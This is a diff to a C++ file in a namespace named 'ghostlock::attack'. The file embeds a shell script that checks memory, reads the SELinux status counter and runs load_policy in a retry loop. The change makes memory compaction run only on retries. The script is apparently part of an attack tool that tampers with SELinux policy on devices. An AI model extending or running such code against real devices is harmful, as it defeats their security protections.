@@ -634,8 +634,12 @@ namespace ghostlock::attack {
             "}\n"
             /* Memory headroom, measured not assumed (2026-11-29): the policy
              * load's order-4 kmalloc fails on a fragmented buddy, not on a
-             * short free count. Log what the allocator has, reclaim page cache
-             * and compact before asking for the block. */
+             * short free count. The prep is a RETRY lever, not a prologue: the
+             * first attempt runs bare (it succeeds on every device measured;
+             * the prep's sync + compact cost 11-30 s on the memory-heavy tcp
+             * route, 2026-12-13), and only a failed load -- meaning the buddy
+             * really is short of order-4 blocks -- runs mem_prep and redraws.
+             * Record: external/port/fixup-memory-2026-11-29/README.md. */
             "mem_probe() {\n"
             "  mf=$(awk '/^MemFree:/{print $2}' /proc/meminfo 2>/dev/null)\n"
             "  ma=$(awk '/^MemAvailable:/{print $2}' /proc/meminfo 2>/dev/null)\n"
@@ -680,8 +684,10 @@ namespace ghostlock::attack {
             "    sleep 2\n"
             "    continue\n"
             "  fi\n"
-            "  mem_prep\n"
-            "  mem_probe\n"
+            "  if [ \"$i\" -gt 1 ]; then\n"
+            "    mem_prep\n"
+            "    mem_probe\n"
+            "  fi\n"
             "  BEFORE_POLICYLOAD=$(od -An -tu4 -j12 -N4 /sys/fs/selinux/status 2>/dev/null | tr -d ' ')\n"
             "  load_policy \"$POLICY\" >>\"$LOG\" 2>&1 &\n"
             "  LPID=$!\n"
